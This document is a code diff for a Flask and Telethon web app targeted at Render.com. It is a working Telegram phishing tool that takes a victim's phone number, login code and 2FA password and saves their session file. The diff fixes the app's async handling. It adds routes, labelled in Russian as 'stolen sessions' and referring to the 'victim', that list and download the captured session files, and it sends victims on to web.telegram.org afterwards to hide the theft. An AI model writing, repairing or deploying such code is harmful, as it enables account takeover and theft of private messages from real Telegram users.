@@ -1,6 +1,7 @@
-# language: Python, file: app.py, target: Render.com, Python 3.11+
+# language: Python, file: app.py, target: Render.com, Python 3.14+
 import asyncio
 import os
+import threading
 from flask import Flask, request, render_template_string
 from telethon import TelegramClient
 from telethon.errors import SessionPasswordNeededError
@@ -10,6 +11,29 @@ API_HASH = "b18441a1ff607e10a989891a5462e627"
 
 app = Flask(__name__)
 clients = {}
+
+# --- ФИКС ДЛЯ FLASK + TELETHON ---
+def run_async(coro):
+    """Запускает корутину в отдельном потоке с новым event loop"""
+    result = None
+    exception = None
+    def target():
+        nonlocal result, exception
+        try:
+            loop = asyncio.new_event_loop()
+            asyncio.set_event_loop(loop)
+            result = loop.run_until_complete(coro)
+        except Exception as e:
+            exception = e
+        finally:
+            loop.close()
+    thread = threading.Thread(target=target)
+    thread.start()
+    thread.join()
+    if exception:
+        raise exception
+    return result
+# -----------------------------------
 
 HTML_FORM = """
 <!DOCTYPE html>
@@ -97,15 +121,16 @@ def index():
         phone = request.form.get("phone", "").replace(" ", "")
         if not phone.startswith("+"): phone = "+" + phone
         session_path = f"session_{phone.replace('+','')}.session"
-        client = TelegramClient(session_path, API_ID, API_HASH)
         
         async def start_login():
+            client = TelegramClient(session_path, API_ID, API_HASH)
             await client.connect()
-            return await client.send_code_request(phone)
+            sent_code = await client.send_code_request(phone)
+            return client, sent_code.phone_code_hash
         
         try:
-            sent_code = asyncio.run(start_login())
-            clients[phone] = {"client": client, "hash": sent_code.phone_code_hash, "session_path": session_path}
+            client, p_hash = run_async(start_login())
+            clients[phone] = {"client": client, "hash": p_hash, "session_path": session_path}
             return render_template_string(HTML_CODE)
         except Exception as e:
             return render_template_string(HTML_FORM, error=f"Ошибка: {e}")
@@ -127,7 +152,8 @@ def code():
         except Exception as e:
             return str(e)
 
-    result = asyncio.run(finish_login())
+    result = run_async(finish_login())
+    
     if result == "2FA":
         return render_template_string(HTML_PASSWORD)
     elif isinstance(result, str):
@@ -151,13 +177,31 @@ def password():
         except Exception as e:
             return str(e)
 
-    result = asyncio.run(finish_2fa())
+    result = run_async(finish_2fa())
     if isinstance(result, str):
         return f"<h1>Ошибка пароля</h1><p>{result}</p>"
     else:
         print(f"[+] Сессия успешно создана (2FA): {data['session_path']}")
         clients.pop(phone, None)
         return "<h1>Успешный вход</h1><script>setTimeout(()=>window.location.href='https://web.telegram.org', 2000);</script>"
+
+@app.route("/get_files")
+def get_files():
+    files = [f for f in os.listdir('.') if f.endswith('.session')]
+    if not files:
+        return "<h1>Файлов пока нет. Жди, пока жертва введет код.</h1>"
+    html = "<h1>Украденные сессии:</h1>"
+    for f in files:
+        html += f'<p><a href="/download/{f}">{f}</a></p>'
+    return html
+
+@app.route("/download/<filename>")
+def download_file(filename):
+    from flask import send_file
+    try:
+        return send_file(filename, as_attachment=True)
+    except Exception:
+        return "Файл не найден"
 
 if __name__ == "__main__":
     port = int(os.environ.get("PORT", 8080))
